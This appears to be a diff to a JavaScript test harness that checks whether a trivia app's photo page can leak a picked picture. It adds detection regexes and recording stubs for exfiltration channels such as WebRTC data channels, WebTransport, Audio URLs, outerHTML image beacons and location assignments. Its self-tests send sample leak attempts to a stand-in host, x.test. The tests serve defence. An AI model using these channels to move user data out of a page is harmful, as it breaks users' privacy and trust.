@@ -54,7 +54,9 @@ var DOORS = [['import()', /\bimport\s*\(/], ['location.href, assign or replace',
   ['OffscreenCanvas', /OffscreenCanvas|convertToBlob/], ['createImageBitmap', /createImageBitmap/], ['btoa', /\bbtoa\s*\(/],
   ['a script, img, iframe, link, form, a, object or embed element', /createElement\s*\(\s*["'](script|img|iframe|link|form|a|object|embed|audio|video|source)["']/i],
   ['a src, href or action set by setAttribute', /setAttribute\s*\(\s*["'](src|href|action|formaction|srcset|poster|ping)["']/i], ['a form submit', /\.(request)?[sS]ubmit\s*\(/],
-  ['a Worker', /\bnew\s+(Shared)?Worker\s*\(|importScripts/], ['the clipboard', /clipboard/], ['srcdoc or srcset', /srcdoc|srcset/], ['a .href set', /\.href\s*=[^=]/], ['document.write', /document\s*\.\s*write/]];
+  ['a Worker', /\bnew\s+(Shared)?Worker\s*\(|importScripts/], ['the clipboard', /clipboard/], ['srcdoc or srcset', /srcdoc|srcset/], ['a .href set', /\.href\s*=[^=]/], ['document.write', /document\s*\.\s*write/],
+  ['WebRTC or WebTransport', /RTCPeerConnection|RTCDataChannel|createDataChannel|WebTransport/], ['new Audio(url)', /\bnew\s+Audio\s*\(/], ['outerHTML', /outerHTML/],
+  ['a bare location assignment', /\blocation\s*=[^=]/]];
 PHONE_PICTURE_FILES.forEach(function (f) {
   var src = readFile(f), hits = DOORS.filter(function (b) { return b[1].test(src); }).map(function (b) { return b[0]; });
   show(f + ': no other door out (' + DOORS.map(function (b) { return b[0]; }).join(', ') + ')', hits.length === 0, hits.join(', '));
@@ -150,9 +152,17 @@ function setTimeout(f) { TIMERS.push(f); return TIMERS.length; }
 function clearTimeout() {}
 function requestAnimationFrame() { return 0; }
 function cancelAnimationFrame() {}
-var location = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html',
+var LOC = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html',
   assign: function (u) { out('a page move', u); }, replace: function (u) { out('a page move', u); }, reload: function () {} };
-Object.defineProperty(location, 'href', { get: function () { return 'https://venueplay.com.au' + this.pathname + this.search; }, set: function (u) { out('a page move', u); } });
+/* location is an accessor on the global (not a var), so window.location = url and a bare location = url are recorded as a page move */
+Object.defineProperty(window, 'location', { configurable: true, get: function () { return LOC; }, set: function (u) { out('a page move', u); } });
+Object.defineProperty(LOC, 'href', { get: function () { return 'https://venueplay.com.au' + this.pathname + this.search; }, set: function (u) { out('a page move', u); } });
+/* WebRTC, WebTransport and Audio: each can carry bytes or a GET out of the phone, so any use is a failure (added 18 Nov, review 2 of the tests) */
+function RTCDataChannel(label) { out('RTCPeerConnection.createDataChannel', label); this.send = function (m) { out('RTCDataChannel.send', m); }; }
+function RTCPeerConnection(cfg) { out('RTCPeerConnection', cfg); this.createDataChannel = function (l) { return new RTCDataChannel(l); }; }
+function WebTransport(u) { out('WebTransport', u); }
+function Audio(u) { if (u !== undefined) out('new Audio', u); this.play = function () { return Promise.resolve(); }; }
+Object.defineProperty(Audio.prototype, 'src', { get: function () { return this.__s || ''; }, set: function (u) { this.__s = u; out('Audio.src', u); } });
 var history = { replaceState: function (s, t, u) { PAGEURLS.push(String(u)); VALS.push('address bar: ' + asText(u) + asText(s)); }, pushState: function (s, t, u) { out('history.pushState', String(u) + asText(s)); } };
 function storage(name) { return { getItem: function (k) { return (name + k) in STORE ? STORE[name + k] : null; }, setItem: function (k, v) { STORE[name + k] = String(v); VALS.push(name + k + ': ' + String(v)); }, removeItem: function (k) { delete STORE[name + k]; } }; }
 var localStorage = storage('local:'), sessionStorage = storage('session:');
@@ -186,6 +196,8 @@ El.prototype.toDataURL = function () { note('toDataURL'); return 'data:image/png
 El.prototype.toBlob = function (cb) { note('toBlob'); if (cb) Promise.resolve().then(function () { cb({}); }); };
 El.prototype.submit = El.prototype.requestSubmit = function () { out('a form submit', this.attrs); };
 El.prototype.insertAdjacentHTML = function (w, h) { if (/\b(src|href|srcset|action|poster|data|ping)\s*=|url\s*\(/i.test(h)) out('HTML with a src', h); };
+Object.defineProperty(El.prototype, 'outerHTML', { get: function () { return this.__ohtml || ''; }, set: function (v) {
+  this.__ohtml = String(v); if (/\b(src|href|srcset|action|poster|data|ping)\s*=|url\s*\(/i.test(this.__ohtml)) out('HTML with a src', v); } });
 ['src', 'href', 'action', 'srcdoc', 'srcset', 'poster', 'data', 'ping', 'formAction'].forEach(function (k) {
   Object.defineProperty(El.prototype, k, { get: function () { return (this.__u && this.__u[k]) || ''; }, set: function (v) {
     (this.__u = this.__u || {})[k] = v; if (!made(v)) out(this.tagName.toLowerCase() + '.' + k, v); } });
@@ -204,6 +216,7 @@ var document = {
   head: new El('head'), body: new El('body'),
   write: function (h) { out('document.write', h); }, writeln: function (h) { out('document.write', h); }
 };
+Object.defineProperty(document, 'location', { get: function () { return LOC; }, set: function (u) { out('a page move', u); } });
 Object.defineProperty(document, 'cookie', { get: function () { return ''; }, set: function (v) { out('document.cookie', v); } });
 /* A picked file: the browser opens it as a picture, then the page draws it on a canvas. */
 function Image() { this.naturalWidth = 0; this.naturalHeight = 0; }
@@ -323,7 +336,7 @@ async function settled() { for (var i = 0; i < 6; i++) await settle(); }
 
 
   print('\nthe other doors out of the page');
-  show('no picture by another door: no Image or element src/href but the picked file\'s blob URL, no HTML or style with a src, cookie, postMessage, window.open, page move, form submit, Worker, share, clipboard, IndexedDB, Cache, service worker or Supabase storage, table, function or channel call',
+  show('no picture by another door: no Image, Audio or element src/href but the picked file\'s blob URL, no HTML (innerHTML, outerHTML) or style with a src, cookie, postMessage, window.open, page move (also a bare location = url), form submit, WebRTC data channel, WebTransport, Worker, share, clipboard, IndexedDB, Cache, service worker or Supabase storage, table, function or channel call',
     OUT.length === 0, OUT.join(', '));
   var leaks = photoIn(VALS);
   show('every value the page handed to anything (calls, storage, address bar, any door) carries none of the photo: not its bytes, as a list, as base64, or in a data: URL; nothing over 2000 characters',
@@ -338,6 +351,16 @@ async function settled() { for (var i = 0; i < 6; i++) await settle(); }
   show('the recorders catch an Image beacon, a script src, a cookie, a postMessage, an <img> in HTML, a page move, window.open and a canvas toDataURL',
     seen === 'Image.src|script.src|document.cookie|postMessage|HTML with a src|a page move|window.open' && OTHER[OTHER.length - 1] === 'toDataURL', seen + ' / ' + OTHER.join(','));
   OTHER.pop();
+  var o1 = OUT.length;
+  (0, eval)('var pc = new RTCPeerConnection({}); pc.createDataChannel("x").send("1"); new Audio("https://x.test/a.mp3?d=1"); var au = new Audio(); au.src = "https://x.test/b.mp3";' +
+    'document.getElementById("waitList").outerHTML = "<img src=\'https://x.test/p.gif\'>"; window.location = "https://x.test/"; location = "https://x.test/"; document.location = "https://x.test/";');
+  var seen2 = OUT.slice(o1).join('|');
+  show('the recorders catch a WebRTC data channel (made and sent on), new Audio(url), an Audio src set later, an <img> set by outerHTML, and a bare window.location, location and document.location assignment',
+    seen2 === 'RTCPeerConnection|RTCPeerConnection.createDataChannel|RTCDataChannel.send|new Audio|Audio.src|HTML with a src|a page move|a page move|a page move', seen2);
+  var sample = 'x = new RTCPeerConnection(); c = pc.createDataChannel("a"); new WebTransport(u); new Audio(u); el.outerHTML = h; window.location = u; location = u; document.location = u;';
+  var hitNames = DOORS.filter(function (d) { return d[1].test(sample); }).map(function (d) { return d[0]; });
+  show('the file look sees what it looks for: WebRTC, WebTransport, new Audio(, outerHTML and a bare location assignment are all on its list, and a == compare is not',
+    ['WebRTC or WebTransport', 'new Audio(url)', 'outerHTML', 'a bare location assignment'].every(function (n) { return hitNames.indexOf(n) >= 0; }) && !/\blocation\s*=[^=]/.test('if (location == u) {}'), hitNames.join(','));
   var slice = Array.prototype.slice.call(PHOTO.data, FP.at, FP.at + 300);
   var tries = [slice.join(','), JSON.stringify(PHOTO.data).slice(0, 4000), 'data:image/png;base64,' + b64(slice.slice(1)), 'https://x.test/p?d=' + encodeURIComponent(b64(slice.slice(2))),
     'x' + b64(slice) + 'y', 'https://x.test/p.gif?d=' + slice.slice(0, 24).join(','), 'https://x.test/p.gif?d=' + b64(slice.slice(0, 30))];   // the last two are too short for the general rules: only the photo's own bytes find them
